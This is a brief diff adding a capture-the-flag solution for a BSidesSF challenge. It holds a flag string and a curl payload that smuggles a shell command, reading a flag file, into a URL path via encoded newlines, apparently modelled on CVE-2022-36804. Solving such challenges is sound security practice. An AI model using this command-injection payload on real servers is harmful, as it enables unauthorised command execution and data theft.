@@ -1,0 +1,3 @@
+CTF{this-was-like-bit-bucket-cve-2022-36804}
+
+Payload: curl --path-as-is "https://gitfab-3ea4455a.challenges.bsidessf.net/file/a%22%0acat%20/home/ctf/flag.txt%0a%23"
